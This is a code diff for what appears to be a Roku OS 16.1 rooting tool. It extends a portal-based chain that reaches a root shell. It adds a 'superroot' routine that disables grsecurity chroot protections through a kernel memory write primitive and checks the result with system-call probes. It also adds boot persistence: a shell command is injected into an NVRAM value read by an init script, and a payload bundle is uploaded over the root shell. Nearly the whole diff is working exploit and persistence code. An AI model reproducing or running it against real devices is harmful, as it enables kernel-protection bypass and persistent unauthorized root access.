@@ -578,13 +578,201 @@ async function waitRootPort(transport, host, port, timeoutMs, signal) {
   return false;
 }
 
+export const ROKU161_SUPERROOT_REQUIRED_PROBES = [
+  'mount_tmpfs', 'mount_proc', 'klogctl', 'chmod', 'mknod',
+  'unix_bind', 'unix_connect', 'shmget', 'shmat', 'sysctl',
+];
+
+function parseSuperrootProbes(text, probes) {
+  const raw = String(text ?? '');
+  const hit = (name, re) => { if (re.test(raw)) probes[name] = true; };
+  hit('klogctl', /\[probe\]\s*klogctl\(READ_ALL\)\s*=\s*-?\d+\s*\(ok\)/i);
+  hit('mount_tmpfs', /\[probe\]\s*mount\(tmpfs\)\s*=\s*0\s*\(ok\)/i);
+  hit('mount_proc', /\[probe\]\s*mount\(proc\)\s*=\s*0\s*\(ok\)/i);
+  hit('chmod', /\[probe\]\s*chmod\(0777\)\s*=\s*0\s*\(ok\)/i);
+  hit('mknod', /\[probe\]\s*mknod\(c 1 3\)\s*=\s*0\s*\(ok\)/i);
+  hit('unix_bind', /\[probe\]\s*unix bind\s*=\s*0\s*\(ok\)/i);
+  hit('unix_connect', /\[probe\]\s*unix connect\s*=\s*0\s*\(ok\)/i);
+  hit('shmget', /\[probe\]\s*shmget\s*=\s*\d+\s*\(ok\)/i);
+  hit('shmat', /\[probe\]\s*shmat\s*=\s*ok/i);
+  hit('klogctl', /PROBE_DMESG_RC=0\b/);
+  hit('mount_tmpfs', /PROBE_MOUNT_RC=0\b/);
+  hit('mount_proc', /PROBE_PROC_RC=0\b/);
+  hit('chmod', /PROBE_CHMOD_RC=0\b/);
+  hit('mknod', /PROBE_MKNOD_RC=0\b/);
+  hit('sysctl', /PROBE_SYSCTL_RC=0\b/);
+  return probes;
+}
+
+function flagAddress(target, flag) {
+  const sr = target?.superroot || {};
+  const flags = sr.flags || {};
+  if (flag === 'grsec_lock') return String(sr.grsec_lock || '');
+  const block = parseInt(String(sr.grsec_block || ''), 16);
+  const off = parseInt(String(flags[flag] ?? ''), 16);
+  if (!Number.isFinite(block) || !Number.isFinite(off)) return '';
+  return '0x' + ((block + off) >>> 0).toString(16);
+}
+
+async function rollbackRoku161Superroot(transport, host, rootPort, target, applied, log) {
+  const restored = [], failed = [];
+  if (!applied.length) return { ok: true, restored, failed };
+  try {
+    // NUNCA usar srpatch w <addr> 1: o GhostLock tem side-effect *(value)=target-4
+    // e escrever valor 1 causaria write no endereco 1 (panic/reboot). Restore seguro
+    // e' via sysctl (srpatch restore le /tmp/sr_state); se grsec bloquear, reboot limpa.
+    await rootShellExec(transport, host, 'cd /tmp/miragem; ./srpatch restore 2>&1; echo RC=$?', { port: rootPort, timeoutMs: 20000 });
+    const flags = applied.join(' ');
+    const vc = await rootShellExec(transport, host,
+      `for f in ${flags}; do printf "$f="; cat /proc/sys/kernel/grsecurity/$f 2>&1; done; echo RB_DONE`,
+      { port: rootPort, timeoutMs: 12000 });
+    for (const flag of applied) {
+      const m = new RegExp(`(?:^|[\\s#])${flag}=([0-9]+)`).exec(vc.output);
+      if (m && m[1] === '1') restored.push(flag); else failed.push(flag);
+    }
+  } catch { for (const f of applied) failed.push(f); }
+  log(t('r161LogSuperrootRollback', { restored: restored.length, failed: failed.join(',') || '0' }), failed.length ? 'warn' : 'info');
+  return { ok: failed.length === 0, restored, failed, note: failed.length ? 'reboot_required' : '' };
+}
+
+/**
+ * Automatic 16.1 superroot (RAM only): stages srpatch/target.env and applies
+ * target.superroot.apply one flag at a time via `srpatch step <flag> --no-prim`
+ * (GhostLock direct .data writes; never kread2/--dry, never sroot_tool sysctl;
+ * grsec_lock stays 1). Verifies real probes and rolls back flags on failure.
+ */
+export async function runRoku161Superroot(transport, {
+  host, rootPort = ROKU161_ROOT_PORT, target = null,
+  srpatchBytes = null, staged = true,
+  onLog = defaultLogger, onStage = () => {}, signal = null,
+} = {}) {
+  const logs = [];
+  const t0 = nowMs();
+  const log = (msg, level = 'info') => { const e = { t: nowMs() - t0, level, msg }; logs.push(e); try { onLog(msg, level, e); } catch { /* ignore */ } };
+  const stage = (s) => { try { onStage(s); } catch { /* ignore */ } };
+  const result = { ok: false, verified: false, applied: [], probes: {}, probeResults: [], sysctls: {}, lock: null, rollback: null, error: '', logs };
+  let applied = [];
+  try {
+    if (!host) throw new Error(t('portalErrNoHost'));
+    if (!target) throw new Error(t('r161ErrTargetInvalid', { reason: 'target' }));
+    const sr = target.superroot || {};
+    const applyRaw = Array.isArray(sr.apply) ? sr.apply.filter((x) => /^[a-z0-9_]+$/.test(String(x))) : [];
+    const preferred = ['chroot_findtask', 'chroot_deny_unix', 'chroot_deny_mount', 'chroot_deny_shmat', 'chroot_deny_chroot',
+      'chroot_enforce_chdir', 'chroot_deny_chmod', 'chroot_deny_mknod', 'chroot_restrict_nice', 'chroot_deny_bad_rename',
+      'chroot_caps', 'chroot_deny_sysctl'];
+    const apply = [...preferred.filter((x) => applyRaw.includes(x)), ...applyRaw.filter((x) => !preferred.includes(x))];
+    if (!apply.length) throw new Error(t('r161ErrSuperrootMissing'));
+    if (!/^0x[0-9a-fA-F]{1,8}$/.test(String(sr.grsec_block || '')) || !/^0x[0-9a-fA-F]{1,8}$/.test(String(sr.grsec_lock || ''))) {
+      throw new Error(t('r161ErrSuperrootMissing'));
+    }
+    const srpatch = srpatchBytes ? normalizeBytes(srpatchBytes) : null;
+    if (!staged && !srpatch) throw new Error(t('r161ErrSuperrootMissing'));
+    stage('superroot');
+    if (staged) {
+      const copyCmd = 'for p in /proc/[0-9]*/root/incoming/w; do if [ -f "$p/s" ] && [ -f "$p/e" ]; then mkdir -p /tmp/miragem /tmp/appx; cp "$p/s" /tmp/miragem/srpatch && chmod 755 /tmp/miragem/srpatch && cp "$p/e" /tmp/miragem/target.env && cp "$p/e" /tmp/appx/target.env && chmod 644 /tmp/miragem/target.env /tmp/appx/target.env && echo SRPATCH_STAGED; break; fi; done';
+      const cr = await rootShellExec(transport, host, copyCmd, { port: rootPort, timeoutMs: 12000 });
+      if (!cr.ok || !/SRPATCH_STAGED/.test(cr.output)) {
+        throw new Error(t('r161ErrSuperrootStage', { out: (cr.output || '').slice(-200) || '?' }));
+      }
+    } else {
+      const envText = targetEnvFromTarget(target);
+      const b64 = bytesToBase64(srpatch);
+      const envB64 = bytesToBase64(utf8Encode(envText));
+      const prep = await rootShellExec(transport, host, 'mkdir -p /tmp/miragem /tmp/appx; : > /tmp/miragem/srpatch', { port: rootPort, timeoutMs: 8000 });
+      if (!prep.ok) throw new Error(t('r161ErrSuperrootStage', { out: (prep.output || '').slice(-120) || '?' }));
+      for (let i = 0; i < b64.length; i += 16000) {
+        const chunk = b64.slice(i, i + 16000);
+        const r = await rootShellExec(transport, host, `printf '%s' '${chunk}' | busybox base64 -d >> /tmp/miragem/srpatch`, { port: rootPort, timeoutMs: 12000 });
+        if (!r.ok) throw new Error(t('r161ErrSuperrootStage', { out: 'upload' }));
+      }
+      for (const path of ['/tmp/miragem/target.env', '/tmp/appx/target.env']) {
+        const w = await rootShellExec(transport, host, `printf '%s' '${envB64}' | busybox base64 -d > ${path}`, { port: rootPort, timeoutMs: 8000 });
+        if (!w.ok) throw new Error(t('r161ErrSuperrootStage', { out: 'target.env' }));
+      }
+      const ch = await rootShellExec(transport, host, 'chmod 755 /tmp/miragem/srpatch; chmod 644 /tmp/miragem/target.env /tmp/appx/target.env; echo SRPATCH_STAGED', { port: rootPort, timeoutMs: 8000 });
+      if (!ch.ok || !/SRPATCH_STAGED/.test(ch.output)) throw new Error(t('r161ErrSuperrootStage', { out: (ch.output || '').slice(-120) || '?' }));
+    }
+    log(t('r161LogSuperrootStart', { count: apply.length }), 'info');
+    const probes = {};
+    for (const flag of apply) {
+      if (signal && signal.aborted) throw Object.assign(new Error(t('portalErrCancelled')), { cancelled: true });
+      const cmd = `cd /tmp/miragem; ./srpatch step ${flag} --no-prim 2>&1; rc=$?; echo RC=$rc; printf 'VAL='; cat /proc/sys/kernel/grsecurity/${flag} 2>&1`;
+      let stepOk = false, lastOut = '';
+      for (let attempt = 1; attempt <= 3 && !stepOk; attempt++) {
+        const r = await rootShellExec(transport, host, cmd, { port: rootPort, timeoutMs: 25000 });
+        lastOut = r.output || '';
+        parseSuperrootProbes(lastOut, probes);
+        stepOk = r.ok && new RegExp(`\\[step\\] OK:\\s*${flag}\\s*=\\s*0`).test(lastOut) && /RC=0\b/.test(lastOut) && /VAL=0\b/.test(lastOut);
+        if (!stepOk && attempt < 3) await sleep(120);
+      }
+      log(t('r161LogSuperrootFlag', { flag, state: stepOk ? 'ok' : 'fail' }), stepOk ? 'dim' : 'warn');
+      if (!stepOk) {
+        result.error = t('r161ErrSuperrootStep', { flag, out: (lastOut || '').slice(-220) || '?' });
+        throw new Error(result.error);
+      }
+      applied.push(flag);
+    }
+    result.applied = applied.slice();
+    const pr = await rootShellExec(transport, host, 'cd /tmp/miragem; ./srpatch probe 2>&1; echo RC=$?', { port: rootPort, timeoutMs: 20000 });
+    parseSuperrootProbes(pr.output, probes);
+    const probeCmd = [
+      'touch /tmp/probe_chmod; chmod 600 /tmp/probe_chmod; chmod 777 /tmp/probe_chmod; echo PROBE_CHMOD_RC=$?; rm -f /tmp/probe_chmod',
+      'rm -f /tmp/probe_node; mknod /tmp/probe_node c 1 3; echo PROBE_MKNOD_RC=$?; rm -f /tmp/probe_node',
+      'v=$(cat /proc/sys/kernel/printk); echo "$v" > /proc/sys/kernel/printk; echo PROBE_SYSCTL_RC=$?',
+      'dmesg >/dev/null 2>&1; echo PROBE_DMESG_RC=$?',
+      'mkdir -p /tmp/probe_mnt; mount -t tmpfs -o size=1m tmpfs /tmp/probe_mnt; a=$?; [ $a -eq 0 ] && umount /tmp/probe_mnt; echo PROBE_MOUNT_RC=$a',
+      'mkdir -p /tmp/probe_proc; mount -t proc proc /tmp/probe_proc; a=$?; [ $a -eq 0 ] && umount /tmp/probe_proc; echo PROBE_PROC_RC=$a',
+    ].join('; ');
+    const shp = await rootShellExec(transport, host, probeCmd, { port: rootPort, timeoutMs: 20000 });
+    parseSuperrootProbes(shp.output, probes);
+    const verifyFlags = apply.join(' ');
+    const vc = await rootShellExec(transport, host,
+      `for f in ${verifyFlags}; do printf "$f="; cat /proc/sys/kernel/grsecurity/$f 2>&1; done; printf 'grsec_lock='; cat /proc/sys/kernel/grsecurity/grsec_lock 2>&1; echo RC=$?`,
+      { port: rootPort, timeoutMs: 15000 });
+    for (const flag of apply) {
+      const m = new RegExp(`(?:^|[\\s#])${flag}=([0-9]+)`).exec(vc.output);
+      result.sysctls[flag] = m ? m[1] : '';
+      if (m && m[1] === '0') probes[flag] = true;
+    }
+    const lm = /grsec_lock=([0-9]+)/.exec(vc.output);
+    result.lock = lm ? lm[1] : '';
+    result.probes = probes;
+    result.probeResults = ROKU161_SUPERROOT_REQUIRED_PROBES.map((name) => ({ name, ok: !!probes[name] }));
+    const missingProbes = result.probeResults.filter((x) => !x.ok).map((x) => x.name);
+    const flagsOk = apply.every((f) => result.sysctls[f] === '0');
+    const lockOk = result.lock === '1';
+    result.verified = missingProbes.length === 0 && flagsOk && lockOk;
+    result.ok = result.verified;
+    for (const prb of result.probeResults) log(t('r161LogSuperrootProbe', { name: prb.name, state: prb.ok ? 'ok' : 'fail' }), prb.ok ? 'dim' : 'warn');
+    if (!result.verified) {
+      const missing = [
+        ...(missingProbes.length ? [`probes:${missingProbes.join(',')}`] : []),
+        ...(!flagsOk ? [`flags:${apply.filter((f) => result.sysctls[f] !== '0').join(',')}`] : []),
+        ...(!lockOk ? [`grsec_lock=${result.lock || '?'}`] : []),
+      ];
+      throw new Error(t('r161ErrSuperrootProbes', { missing: missing.join(' ') || '?' }));
+    }
+    log(t('r161LogSuperrootOk', { count: applied.length, probes: result.probeResults.filter((x) => x.ok).length }), 'ok');
+    stage('superroot_done');
+    return result;
+  } catch (e) {
+    result.error = e.message || String(e);
+    if (applied.length) {
+      try { result.rollback = await rollbackRoku161Superroot(transport, host, rootPort, target, applied, log); } catch { result.rollback = { ok: false, restored: [], failed: applied.slice() }; }
+    }
+    log(t('r161LogSuperrootFail', { err: result.error }), 'error');
+    return result;
+  }
+}
+
 /**
  * Run the full validated 16.1.4 chain: DCL uid33 -> root_orch3 -> root shell.
  * Returns { ok, root, rootVerified, targetVerified, output, rootPort, target, logs, error }.
  */
 export async function runRoku161PortalRoot(transport, {
   host, portalPort = 80, username = 'rokudev', password = '',
-  device = null, kernelsDoc = null, helperBytes = null,
+  device = null, kernelsDoc = null, helperBytes = null, srpatchBytes = null,
+  applySuperroot = null,
   derivedTarget = null, allowUnvalidated = false, confirmUnvalidated = false,
   onLog = defaultLogger, onStage = () => {}, signal = null,
   rootTimeoutMs = 90000, uploadRetries = 4,
@@ -593,7 +781,7 @@ export async function runRoku161PortalRoot(transport, {
   const t0 = nowMs();
   const log = (msg, level = 'info') => { const e = { t: nowMs() - t0, level, msg }; logs.push(e); try { onLog(msg, level, e); } catch { /* ignore */ } };
   const stage = (s) => { try { onStage(s); } catch { /* ignore */ } };
-  const result = { ok: false, root: false, rootVerified: false, targetVerified: false, target: null, rootPort: 0, output: '', logs, error: '', tempTags: [], unvalidated: false };
+  const result = { ok: false, root: false, rootVerified: false, targetVerified: false, target: null, rootPort: 0, output: '', logs, error: '', tempTags: [], unvalidated: false, superroot: null, superrootVerified: false };
   try {
     if (!host) throw new Error(t('portalErrNoHost'));
     const pass = password == null ? '' : String(password);
@@ -622,10 +810,17 @@ export async function runRoku161PortalRoot(transport, {
     const rootPort = Number(target.root_chain.root_port) || ROKU161_ROOT_PORT;
     result.rootPort = rootPort;
     const helper = normalizeBytes(helperBytes);
+    const wantSuperroot = applySuperroot === null ? !!srpatchBytes : !!applySuperroot;
+    if (wantSuperroot && !srpatchBytes) throw new Error(t('r161ErrSuperrootMissing'));
     const script = utf8Encode(`#!/bin/sh\n/bin/busybox chmod 755 /cgi-bin/pkgs/p\n/cgi-bin/pkgs/p ${args.join(' ')}\n`);
     const tag = 'g' + randomDclTag(5);
     result.tempTags.push(tag);
-    const zip = buildDclZip({ p: { data: helper, mode: 0o755 }, r: { data: script, mode: 0o755 } });
+    const zipFiles = { p: { data: helper, mode: 0o755 }, r: { data: script, mode: 0o755 } };
+    if (wantSuperroot) {
+      zipFiles.s = { data: normalizeBytes(srpatchBytes), mode: 0o755 };
+      zipFiles.e = { data: utf8Encode(targetEnvFromTarget(target)), mode: 0o644 };
+    }
+    const zip = buildDclZip(zipFiles);
     const session = new PortalDclSession(transport, { host, portalPort, username, password: pass, onLog: log, signal });
 
     stage('portal'); log(t('r161LogTargetOk', { id: target.id, build: target.build }), 'ok');
@@ -636,7 +831,8 @@ export async function runRoku161PortalRoot(transport, {
     log(t('r161LogExtract'), 'info');
     await runDclCommand(session, 'busybox mkdir -p /incoming/w', { onLog: log, convertTimeoutMs: 8000, convertRetries: 2 });
     const unzip = await runDclCommand(session, `busybox unzip -o /incoming/devlib_${tag}.zip -d /incoming/w`, { onLog: log, convertTimeoutMs: 12000, convertRetries: 2 });
-    if (!/inflating:\s+p\b/i.test(unzip.output) || !/inflating:\s+r\b/i.test(unzip.output)) {
+    if (!/inflating:\s+p\b/i.test(unzip.output) || !/inflating:\s+r\b/i.test(unzip.output) ||
+        (wantSuperroot && (!/inflating:\s+s\b/i.test(unzip.output) || !/inflating:\s+e\b/i.test(unzip.output)))) {
       throw new Error(t('r161ErrExtract', { out: unzip.output.slice(0, 200) || '?' }));
     }
     const cp = await runDclCommand(session, 'busybox cp /incoming/w/p /cgi-bin/pkgs/p', { onLog: log, convertTimeoutMs: 10000, convertRetries: 2 });
@@ -676,6 +872,14 @@ export async function runRoku161PortalRoot(transport, {
     result.ok = true;
     stage('root_done');
     log(t('r161LogRootOk', { port: rootPort, kernel: target.kernel }), 'ok');
+    if (wantSuperroot) {
+      const srRes = await runRoku161Superroot(transport, {
+        host, rootPort, target, staged: true, onLog: log, onStage: stage, signal,
+      });
+      result.superroot = srRes;
+      result.superrootVerified = !!srRes.verified;
+      if (!srRes.ok) log(t('r161LogSuperrootFail', { err: srRes.error || '?' }), 'error');
+    }
     return result;
   } catch (e) {
     result.error = e.message || String(e);
@@ -796,6 +1000,162 @@ export async function runRoku161ManagerHandoff(transport, {
   } catch (e) {
     result.error = e.message || String(e);
     log(t('r161LogError', { err: result.error }), 'error');
+    return result;
+  }
+}
+
+export function extractZipEntry(zipBytes, name) {
+  try {
+    const files = unzipSync(asBytes(zipBytes));
+    return files[name] ? normalizeBytes(files[name]) : null;
+  } catch { return null; }
+}
+
+const PERSIST_HOOK = '/nvram/SharedObjectNumPages';
+const PERSIST_CONTENT = '; /bin/sh /nvram/miragem/rootpersist/boot.sh';
+const PERSIST_BASE = '/nvram/miragem/rootpersist';
+
+async function uploadBytesViaRootShell(transport, host, rootPort, remotePath, data, log) {
+  const b64 = bytesToBase64(normalizeBytes(data));
+  const prep = await rootShellExec(transport, host, `: > ${remotePath}`, { port: rootPort, timeoutMs: 8000 });
+  if (!prep.ok) throw new Error(t('r161ErrPersistStage', { out: 'prep' }));
+  for (let i = 0; i < b64.length; i += 16000) {
+    const chunk = b64.slice(i, i + 16000);
+    const r = await rootShellExec(transport, host, `printf '%s' '${chunk}' | busybox base64 -d >> ${remotePath}`, { port: rootPort, timeoutMs: 15000 });
+    if (!r.ok) throw new Error(t('r161ErrPersistStage', { out: 'upload' }));
+  }
+  const chk = await rootShellExec(transport, host, `md5sum ${remotePath}`, { port: rootPort, timeoutMs: 8000 });
+  const want = md5(data);
+  if (!chk.ok || !chk.output.includes(want)) throw new Error(t('r161ErrPersistStage', { out: `md5 ${remotePath}` }));
+  log(t('r161LogPersistUploaded', { path: remotePath, size: formatBytes(data.length), md5: want.slice(0, 8) }), 'dim');
+}
+
+/**
+ * Persistencia pos-boot 16.1 via hook NVRAM /nvram/SharedObjectNumPages ->
+ * S20nvram_sharedobject -> boot.sh (uid=501) -> root_orch3/GhostLock -> superroot
+ * -> handoff manager/SSH. RAM-only ate o proximo boot; sem portal/senha/UAF.
+ * action: enable | disable | purge | status (via root shell 23230).
+ */
+export async function runRoku161Persistence(transport, {
+  host, rootPort = ROKU161_ROOT_PORT, target = null,
+  helperBytes = null, srpatchBytes = null, appZipBytes = null, handoffScript = '',
+  action = 'enable', onLog = defaultLogger,
+} = {}) {
+  const logs = [];
+  const t0 = nowMs();
+  const log = (msg, level = 'info') => { const e = { t: nowMs() - t0, level, msg }; logs.push(e); try { onLog(msg, level, e); } catch { /* ignore */ } };
+  const result = { ok: false, action, enabled: false, hook: '', attempts: 0, files: 0, bundleMd5: '', output: '', error: '', logs, targetId: target?.id || '' };
+  try {
+    if (!host) throw new Error(t('portalErrNoHost'));
+    if (action === 'disable' || action === 'purge') {
+      const cmd = action === 'disable'
+        ? `if [ -f ${PERSIST_HOOK} ]; then cur=$(cat ${PERSIST_HOOK} | tr -d '\\r\\n'); if [ "$cur" = '${PERSIST_CONTENT}' ]; then rm -f ${PERSIST_HOOK}; else echo FOREIGN_HOOK >&2; exit 5; fi; fi; if [ -f ${PERSIST_BASE}/SharedObjectNumPages.pre ]; then mv -f ${PERSIST_BASE}/SharedObjectNumPages.pre ${PERSIST_HOOK}; fi; rm -f ${PERSIST_BASE}/ENABLED; printf '0\\n' > ${PERSIST_BASE}/attempts 2>/dev/null || true; chown app:app ${PERSIST_BASE}/attempts 2>/dev/null || true; sync; echo RP_DISABLED`
+        : `if [ -f ${PERSIST_HOOK} ]; then cur=$(cat ${PERSIST_HOOK} | tr -d '\\r\\n'); [ "$cur" = '${PERSIST_CONTENT}' ] && rm -f ${PERSIST_HOOK} || { echo FOREIGN_HOOK >&2; exit 5; }; fi; rm -rf ${PERSIST_BASE}; sync; echo RP_PURGED`;
+      const r = await rootShellExec(transport, host, cmd, { port: rootPort, timeoutMs: 15000 });
+      result.output = (r.output || '').slice(0, 2000);
+      if (!r.ok || !/RP_(DISABLED|PURGED)/.test(r.output)) throw new Error(t('r161ErrPersistAction', { out: result.output.slice(-160) || '?' }));
+      result.ok = true; result.enabled = false;
+      log(action === 'disable' ? t('r161LogPersistDisabled') : t('r161LogPersistPurged'), 'ok');
+      return result;
+    }
+    if (action === 'status') {
+      const cmd = `echo HOOK=$([ -f ${PERSIST_HOOK} ] && cat ${PERSIST_HOOK} | tr -d '\\r\\n' || echo disabled); echo ENABLED=$([ -f ${PERSIST_BASE}/ENABLED ] && echo 1 || echo 0); echo ATTEMPTS=$(cat ${PERSIST_BASE}/attempts 2>/dev/null || echo 0); echo MODE=$(cat ${PERSIST_BASE}/MODE 2>/dev/null || echo '?'); (cd ${PERSIST_BASE} 2>/dev/null && md5sum -c MANIFEST.md5 >/dev/null 2>&1 && echo MANIFEST=OK || echo MANIFEST=FAIL); echo DONE`;
+      const r = await rootShellExec(transport, host, cmd, { port: rootPort, timeoutMs: 12000 });
+      result.output = (r.output || '').slice(0, 2000);
+      result.enabled = /HOOK=; \/bin\/sh \/nvram\/miragem\/rootpersist\/boot\.sh/.test(r.output) && /ENABLED=1/.test(r.output);
+      result.ok = r.ok;
+      result.hook = /HOOK=([^\n]*)/.exec(r.output)?.[1] || '';
+      result.attempts = Number(/ATTEMPTS=(\d+)/.exec(r.output)?.[1] || 0);
+      return result;
+    }
+    if (!target) throw new Error(t('r161ErrTargetInvalid', { reason: 'target' }));
+    if (String(target.root_method || '') !== ROKU161_ROOT_METHOD) throw new Error(t('r161ErrPersistUnsupported'));
+    if (!appZipBytes || !appZipBytes.length) throw new Error(t('r161ErrNoAppZip'));
+    if (!helperBytes || !helperBytes.length) throw new Error(t('r161ErrHelperMissing'));
+    if (target.root_chain?.helper_md5 && md5(helperBytes) !== String(target.root_chain.helper_md5).toLowerCase()) {
+      throw new Error(t('r161ErrHelperMd5', { expected: target.root_chain.helper_md5, got: md5(helperBytes) }));
+    }
+    const files = unzipSync(asBytes(appZipBytes));
+    const appx = {};
+    const get = (name) => (files[name] ? normalizeBytes(files[name]) : null);
+    for (const name of Object.keys(files).sort()) {
+      if (!name.startsWith('bin/')) continue;
+      const base = name.slice(4);
+      if (!base || base.includes('/')) continue;
+      if (base === 'ssh_shadow') { appx[base] = get(name); continue; }
+      if (base === 'legacy_h536x') continue;
+      appx[base] = get(name);
+    }
+    appx['target.env'] = utf8Encode(targetEnvFromTarget(target));
+    appx['target.json'] = utf8Encode(JSON.stringify(target, null, 2) + '\n');
+    appx['root_orch3'] = normalizeBytes(helperBytes);
+    appx['root_orch3.args'] = utf8Encode(roku161RootArgs(target).join(' ') + '\n');
+    const afterPortal = get('data/root_persist_after_portal.sh');
+    if (!afterPortal) throw new Error(t('r161ErrPersistAsset', { file: 'data/root_persist_after_portal.sh' }));
+    appx['rootpersist_after.sh'] = afterPortal;
+    const bootSh = get('data/root_persist_boot.sh');
+    const restoreHook = get('data/root_persist_restore_hook.sh');
+    if (!bootSh || !restoreHook) throw new Error(t('r161ErrPersistAsset', { file: 'data/root_persist_boot.sh' }));
+    appx['restore_hook.sh'] = restoreHook;
+    if (!handoffScript) throw new Error(t('r161ErrPersistAsset', { file: 'handoff.sh' }));
+    appx['handoff.sh'] = utf8Encode(String(handoffScript));
+    appx['handoff.marker'] = utf8Encode('miragem-roku161-handoff\n');
+    if (appx['after_root.sh'] && !appx['after_root_orig.sh']) appx['after_root_orig.sh'] = appx['after_root.sh'];
+    if (!appx['miragemd'] || !appx['srpatch']) throw new Error(t('r161ErrPersistAsset', { file: 'bin/miragemd/srpatch' }));
+    if (srpatchBytes && md5(appx['srpatch']) !== md5(srpatchBytes)) throw new Error(t('r161ErrPersistAsset', { file: 'srpatch md5' }));
+    const manifestLines = [];
+    for (const name of Object.keys(appx).sort()) manifestLines.push(`${md5(appx[name])}  appx/${name}`);
+    const sourceTxt = [
+      `created=${new Date().toISOString()}`,
+      `target_id=${target.id}`,
+      `mode=portal161`,
+      `boot_script=root_persist_boot.sh`,
+      `helper_md5=${md5(helperBytes)}`,
+      `bundle_files=${Object.keys(appx).length}`,
+      '',
+    ].join('\n');
+    const zipEntries = {
+      'MODE': utf8Encode('portal161\n'),
+      'MANIFEST.md5': utf8Encode(manifestLines.join('\n') + '\n'),
+      'SOURCE.txt': utf8Encode(sourceTxt),
+      'boot.sh': [bootSh, { mtime: FIXED_MTIME, attrs: (0o100000 | 0o755) << 16 }],
+      'restore_hook.sh': [restoreHook, { mtime: FIXED_MTIME, attrs: (0o100000 | 0o755) << 16 }],
+    };
+    for (const name of Object.keys(appx).sort()) {
+      const mode = (name === 'ssh_shadow') ? 0o600 : 0o755;
+      zipEntries[`appx/${name}`] = [appx[name], { mtime: FIXED_MTIME, attrs: (0o100000 | mode) << 16 }];
+    }
+    const bundle = zipSync(zipEntries, { level: 6 });
+    result.bundleMd5 = md5(bundle);
+    result.files = Object.keys(appx).length;
+    log(t('r161LogPersistBuild', { files: result.files, size: formatBytes(bundle.length), target: target.id }), 'info');
+    await uploadBytesViaRootShell(transport, host, rootPort, '/tmp/rp-bundle.zip', bundle, log);
+    const cleanupStage = `rm -rf /tmp/rp-stage /tmp/rp-bundle.zip; sync`;
+    const check = await rootShellExec(transport, host,
+      `[ -f /etc/init.d/S20nvram_sharedobject ] && grep -q SharedObjectNumPages /etc/init.d/S20nvram_sharedobject && grep -q shared_object_alloc /etc/init.d/S20nvram_sharedobject && echo HOOK_MECH_OK`,
+      { port: rootPort, timeoutMs: 10000 });
+    if (!check.ok || !/HOOK_MECH_OK/.test(check.output)) throw new Error(t('r161ErrPersistAction', { out: 'S20nvram_sharedobject/SharedObjectNumPages ausente' }));
+    const prep = await rootShellExec(transport, host,
+      `mkdir -p ${PERSIST_BASE}; had=0; if [ -f ${PERSIST_HOOK} ]; then cur=$(cat ${PERSIST_HOOK} | tr -d '\\r\\n'); if [ "$cur" != '${PERSIST_CONTENT}' ]; then if [ ! -f ${PERSIST_BASE}/SharedObjectNumPages.pre ]; then cp -a ${PERSIST_HOOK} ${PERSIST_BASE}/SharedObjectNumPages.pre; fi; fi; fi; [ -f ${PERSIST_BASE}/SharedObjectNumPages.pre ] && had=1; echo "RP_PREP had=$had"`,
+      { port: rootPort, timeoutMs: 12000 });
+    const had = /RP_PREP had=([01])/.exec(prep.output)?.[1] || '0';
+    if (!prep.ok || !/RP_PREP/.test(prep.output)) throw new Error(t('r161ErrPersistAction', { out: (prep.output || '').slice(-160) || 'prep' }));
+    const inst = await rootShellExec(transport, host,
+      `rm -rf /tmp/rp-stage; mkdir -p /tmp/rp-stage; cd /tmp/rp-stage; busybox unzip -o /tmp/rp-bundle.zip >/dev/null; rm -rf ${PERSIST_BASE}/appx; cp -a appx ${PERSIST_BASE}/appx; cp -f boot.sh restore_hook.sh MANIFEST.md5 SOURCE.txt MODE ${PERSIST_BASE}/; chown -R 0:0 ${PERSIST_BASE}/appx ${PERSIST_BASE}/boot.sh ${PERSIST_BASE}/restore_hook.sh ${PERSIST_BASE}/MANIFEST.md5 ${PERSIST_BASE}/SOURCE.txt ${PERSIST_BASE}/MODE 2>/dev/null || true; chmod 755 ${PERSIST_BASE}/boot.sh ${PERSIST_BASE}/restore_hook.sh ${PERSIST_BASE}/appx; chmod 755 ${PERSIST_BASE}/appx/*; chmod 644 ${PERSIST_BASE}/MANIFEST.md5 ${PERSIST_BASE}/SOURCE.txt ${PERSIST_BASE}/MODE; chown app:app ${PERSIST_BASE} 2>/dev/null || chown 501:501 ${PERSIST_BASE} 2>/dev/null || true; chmod 755 ${PERSIST_BASE}; cd ${PERSIST_BASE}; md5sum -c MANIFEST.md5 >/dev/null || { echo MANIFEST_FAIL; exit 6; }; echo "HAD_PRE=${had}" > ${PERSIST_BASE}/ENABLED; echo 0 > ${PERSIST_BASE}/attempts; chown app:app ${PERSIST_BASE}/ENABLED ${PERSIST_BASE}/attempts 2>/dev/null || true; chmod 644 ${PERSIST_BASE}/ENABLED ${PERSIST_BASE}/attempts; echo '${PERSIST_CONTENT}' > ${PERSIST_HOOK}.new; chmod 644 ${PERSIST_HOOK}.new; mv -f ${PERSIST_HOOK}.new ${PERSIST_HOOK}; echo RP_INSTALLED`,
+      { port: rootPort, timeoutMs: 30000 });
+    if (!inst.ok || !/RP_INSTALLED/.test(inst.output)) throw new Error(t('r161ErrPersistAction', { out: (inst.output || '').slice(-200) || 'install' }));
+    const fin = await rootShellExec(transport, host,
+      `cd ${PERSIST_BASE} && md5sum -c MANIFEST.md5 >/dev/null && [ -f ${PERSIST_HOOK} ] && grep -q 'rootpersist/boot.sh' ${PERSIST_HOOK} && [ -f ${PERSIST_BASE}/ENABLED ] && ${cleanupStage} && echo RP_ENABLED`,
+      { port: rootPort, timeoutMs: 15000 });
+    result.output = (fin.output || '').slice(0, 4000);
+    if (!fin.ok || !/RP_ENABLED/.test(fin.output)) throw new Error(t('r161ErrPersistAction', { out: result.output.slice(-200) || 'verify' }));
+    result.ok = true; result.enabled = true; result.hook = PERSIST_CONTENT;
+    log(t('r161LogPersistEnabled', { hook: PERSIST_HOOK, files: result.files, md5: result.bundleMd5.slice(0, 12) }), 'ok');
+    log(t('r161LogPersistRebootHint'), 'warn');
+    return result;
+  } catch (e) {
+    result.error = e.message || String(e);
+    log(t('r161LogPersistFail', { err: result.error }), 'error');
     return result;
   }
 }
